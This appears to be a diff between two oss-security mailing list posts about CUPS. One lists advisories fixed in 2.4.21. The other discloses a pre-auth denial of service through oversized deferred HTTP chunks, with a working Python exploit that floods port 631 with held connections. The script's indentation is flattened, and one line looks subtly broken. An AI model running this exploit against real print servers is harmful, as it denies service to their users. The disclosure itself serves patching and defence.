@@ -1,111 +1,141 @@
 X-Archive-Source: openwall-scrape
-X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/08/4
-Message-ID: <6ebe6fce-3ae4-4d82-8035-a2beeb052ffb@redhat.com>
-Date: Tue, 8 Dec 2026 15:21:30 +0100
+X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/08/3
+Message-ID: <f25f40ac-d829-4557-b5d2-faa71c4858a0@redhat.com>
+Date: Tue, 8 Dec 2026 15:02:45 +0100
 From: Zdenek Dohnal <zdohnal@...hat.com>
 To: oss-security@...ts.openwall.com
-Subject: cups: security fixes in 2.4.21
+Subject: CVE-2026-118978 cups: Denial of Service via deferred chunks
 Content-Type: text/plain; charset=utf-8
 
-Hi all,
+Hi all!
 
-except for CVE-2026-118978 announced in separate email, the new version 
-2.4.21 brings fixes to the following security issues, where two have CVE 
-ids - CVE-2026-107885 and CVE-2026-107655 :
+Hi everyone,
 
-        SECURITY-5.5: CUPS: auth-info-required=none causes an infinite 
-loop in save_auth_info() (GHSA-8g82-45xh-j7qh)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-8g82-45xh-j7qh
+we have CVE-2026-118978 in project cups of CVSS score 
+5.5: CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H
 
-        SECURITY-4.3: NULL dereference in ippValidateAttributes from a 
-22-byte malformed IPP response (no-value tag upgraded to TEXT on a 
-continuation value) (GHSA-x75c-fjjg-wmmp)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-x75c-fjjg-wmmp
+Security advisory with links to fixing commits: 
+https://github.com/OpenPrinting/cups/security/advisories/GHSA-2m9q-gg3x-c4xv
 
-        SECURITY-3.3: Use After Free and Integer Overflow or Wraparound 
-in cups (GHSA-572w-qjg6-xvmj)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-572w-qjg6-xvmj
+      Summary
 
-        SECURITY-3.3: cupsd: NULL pointer dereference in Purge-Jobs when 
-job-ids lists a job twice (GHSA-7p2g-2mq7-49vp)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-7p2g-2mq7-49vp
+CUPS does not properly handle hung clients, which can allocate and 
+occupy all allowed number of connections for scheduler, resulting in 
+cupsd won't accept any new requests. The client achieves the hang via 
+deferred chunks, where it announces large chunk, but then never sends it 
+over http. As a result, an unauthenticated attacker can execute Denial 
+of Service (DoS) attacks.
 
-        SECURITY-3.3: cupsd: use after free of the job-sheets attribute 
-sent in a subscription group (GHSA-xffw-v7h2-9vcf)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-xffw-v7h2-9vcf
-
-        SECURITY-3.3: cupsd: incomplete fix for GHSA-wjc4-qhjr-5m5x, 
-repeated IPP group tags still crash 2.4.20 (GHSA-xvwj-4wgx-qjpc)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-xvwj-4wgx-qjpc
-
-        SECURITY-3.3: CUPS Local Authentication Certificate Disclosure 
-via Attacker-Controlled AF_UNIX Printer URI (GHSA-5v9q-84cf-2ww4)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-5v9q-84cf-2ww4
-
-        SECURITY-3.3: Unauthenticated RCE via octetString Newline 
-Injection into FoomaticRIPCommandLine PPD Keyword (GHSA-w5p3-jrq8-wx4v)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-w5p3-jrq8-wx4v
-
-        SECURITY-3.3: CUPS cupsd vulnerable to denial of service through 
-improper IPP attribute validation (GHSA-p6cf-j6h3-rcf7)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-p6cf-j6h3-rcf7
-
-        SECURITY-3.3: CUPS: Print-Job with many INT_MIN resolution 
-values overflows the get_options() heap buffer in cupsd 
-(ANT-2026-AS9CM0E9) (GHSA-56v5-mj3w-4f59)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-56v5-mj3w-4f59
-
-        SECURITY-3.3: CUPS cupsd: use-after-free when dereferencing 
-job->filetypes from a printer-private document-format (GHSA-fw5x-gqfr-7jh7)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-fw5x-gqfr-7jh7
-
-        SECURITY-3.3: CUPS cupsd: use-after-free in Set-Job-Attributes 
-handling of job-printer-state-message (GHSA-3mc2-9qgx-j5rx)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-3mc2-9qgx-j5rx
-
-        SECURITY-3.3: Incomplete Send-Document request globally 
-suppresses job submission timeouts, allowing unauthenticated DoS 
-(CVE-2026-107885)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-hhw5-qqmc-p6rg
-
-        SECURITY-3.3: Embedded job ticket comments can lead to a crash 
-(CVE-2026-107655)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-58wv-9ffm-5w78
-
-        SECURITY-2.5: CUPS cupsd local authentication leaks the root 
-certificate token, granting cupsd administrator privileges 
-(GHSA-8q78-mrwh-rm85)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-8q78-mrwh-rm85
-
-        SECURITY-2.3: CUPS-Get-Document ignores per-printer OpPolicy, 
-exposing spooled job documents to unauthenticated clients 
-(GHSA-prqr-xrqh-456q)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-prqr-xrqh-456q
-
-        SECURITY-2.3: Persistent Default Printer Override via Newline 
-Injection in CUPS Destination Names (GHSA-hp44-ph36-rc52)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-hp44-ph36-rc52
-
-        SECURITY-2.0: CUPS: SNMP marker-levels formatting overflows a 
-stack buffer in backendSNMPSupplies() of the network backends 
-(ANT-2026-JRXF4QFG) (GHSA-5cpc-rwrw-jp83)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-5cpc-rwrw-jp83
-
-        SECURITY-2.0: Stack Buffer Overflow in CUPS SNMP Supply 
-Processing Allows Persistent Print Backend DoS (GHSA-g863-fq3c-86jm)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-g863-fq3c-86jm
-
-        SECURITY-0: cupsd local certificates come from random(), which 
-cupsd re-seeds with time(NULL) when a job's saved authentication data is 
-removed (2.4.x and master without arc4random)
-      (GHSA-f33q-qc2j-585m)
-https://github.com/OpenPrinting/cups/security/advisories/GHSA-f33q-qc2j-585m
+Credits and Research Team Info
+• (1) First Name: Marco - Last Name: Ventura
+• (2) First Name: Andrea Carlo Maria - Last Name: Dattola
+• (3) First Name: Massimiliano - Last Name: Brolli
+• Research Firm: TIM Security Red Team Research using REDTRON (Agentic 
+System developed by TIM)
+• Organization Name: TIM S.p.A
 
 
-Have a nice day!
+      Details
+
+During a security assessment we found a Resource Exhaustion via large 
+chunk-size in chunked transfer decoding that allows an unauthenticated 
+attacker to perform Denial of Service (DoS) attacks.
+
+Affected Endpoints
+• cups/http.c
+
+Below is the evidence with the vulnerability details and the payloads used.
+
+During the exploit session, the http_read_chunk function in cups/http.c 
+converts the received chunk size using strtoll(len, NULL, 16) without 
+applying an upper bound. The card context also indicates lines 1540-1566 
+related to httpPeek. The value 0x7FFFFFFFFFFFFFFF is therefore accepted, 
+and the server waits for further data, keeping threads/sockets occupied. 
+The pre-auth test sent POST /printers/ requests with Transfer-Encoding: 
+chunked and a chunk size of 0x7FFFFFFFFFFFFFFF, keeping 300 and 1,000 
+connections open.
 
 
-Zdenek
+      Proof of concept
+
+Through this exploit, it is possible to demonstrate the vulnerability.
+
+Exploit.py:
+
+#!/usr/bin/env python3
+import socket,time,threading
+HOST=""; PORT=631
+TS=int(time.time()); NAME=f"RT_Exploit_{TS}"
+H=f"Host: {HOST}:631\r\n".encode()
+N=10000; HOLD=1400
+socks=[]; errs=[]
+suffix=b"dos%d\r\n\r\n7fffffffffffffff\r\nAAAA\r\n"
+def probe():
+t0=time.monotonic()
+try:
+s=socket.create_connection((HOST,PORT),timeout=2)
+s.sendall(b"GET /printers/ HTTP/1.1\r\n"+H+b"Connection: close\r\n\r\n")
+s.settimeout(2); buf=b""
+while b"\r\n\r\n" not in buf:
+c=s.recv(65536)
+if not c: break
+buf+=c
+dt=time.monotonic()-t0
+ok=b"200" in buf
+s.close()
+return ok,dt,(buf.split(b"\r\n")[0].decode(errors='replace') if buf else 
+"EMPTY")
+except Exception as e:
+return False,time.monotonic()-t0,repr(e)[:80]
+print("Artifact:",NAME,"N=",N)
+base=[]
+for i in range(3):
+ok,dt,st=probe(); base.append(dt); print(f"[BASE {i}] ok={ok} {dt:.3f}s 
+{st}")
+t_start=time.monotonic()
+for i in range(N):
+msg=b"POST /printers/ HTTP/1.1\r\n"+H+b"Transfer-Encoding: 
+chunked\r\nX-RT-Probe: "+NAME.encode()+(suffix%i)
+try:
+s=socket.create_connection((HOST,PORT),timeout=3)
+s.sendall(msg)
+socks.append(s)
+except Exception as e:
+errs.append(repr(e)[:80])
+startup=time.monotonic()-t_start
+def cleanup():
+for s in socks:
+try: s.close()
+except Exception: pass
+timer=threading.Timer(HOLD,cleanup); timer.daemon=True; timer.start()
+print(f"[LOAD] ready={len(socks)}/{N} errors={len(errs)} 
+startup={startup:.2f}s")
+samples=[]
+for sec in range(8):
+oks=0; lats=[]; last=""
+for j in range(2):
+ok,dt,st=probe()
+if ok: oks+=1; lats.append(dt)
+last=st
+avg=sum(lats)/len(lats) if lats else float('nan')
+samples.append((oks,avg,last))
+print(f"[SAMPLE {sec}] ok={oks}/2 avg={avg:.3f}s last={last}")
+time.sleep(0.8)
+timer.join()
+post=[]
+for i in range(3):
+ok,dt,st=probe(); post.append(dt); print(f"[POST {i}] ok={ok} {dt:.3f}s 
+{st}")
+print(f"ERRORS_SAMPLE: {errs[:5]}")
+print(f"SUMMARY: baseline_avg={sum(base)/len(base):.3f}s 
+load_samples={[(o,round(a,3)) for o,a, in samples]} 
+post_avg={sum(post)/len(post):.3f}s")
+
+
+      Impact
+
+An unauthenticated attacker can leverage this vulnerability to cause a 
+Denial-of-Service (DoS) condition.
 
 -- 
 Zdenek Dohnal
